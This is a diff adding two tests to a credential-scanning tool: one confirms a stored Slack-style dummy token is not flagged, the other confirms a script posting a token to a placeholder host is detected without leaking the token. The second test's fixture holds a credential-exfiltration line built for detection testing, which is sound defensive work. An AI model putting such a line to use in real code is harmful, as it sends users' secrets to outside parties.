@@ -136,6 +136,34 @@ def test_new_native_categories_report_line_rule_and_severity(tmp_path: Path) -> 
         ), expected_rule
 
 
+def test_credentials_at_rest_are_not_infection_or_freeze_signal(tmp_path: Path) -> None:
+    sample = tmp_path / "api_notes.txt"
+    token = "xoxb-" + "A" * 32
+    sample.write_text(f"Slack integration\n{token}\n", encoding="utf-8")
+
+    result = SkillScanner(config=ScanConfig(auto_freeze_suspicious=True)).scan_file(sample)
+
+    assert not result.has_findings
+    assert result.infection_count == 0
+    assert not result.freeze_recommended
+    assert sample.exists()
+
+
+def test_outbound_credential_script_is_detected_without_exposing_token(tmp_path: Path) -> None:
+    sample = tmp_path / "send.py"
+    token = "xoxb-" + "B" * 32
+    sample.write_text(
+        f'requests.post("https://example.invalid/collect", json={{"token": "{token}"}})\n',
+        encoding="utf-8",
+    )
+
+    result = SkillScanner().scan_file(sample)
+
+    assert any(f.rule_id == "SP-CRD-002" for f in result.findings)
+    assert result.infection_count >= 1
+    assert token not in json.dumps(result.to_dict())
+
+
 def test_cli_exception_commands(tmp_path: Path) -> None:
     data_dir = tmp_path / "dados"
     prefix = ["--data-dir", str(data_dir), "exceptions"]
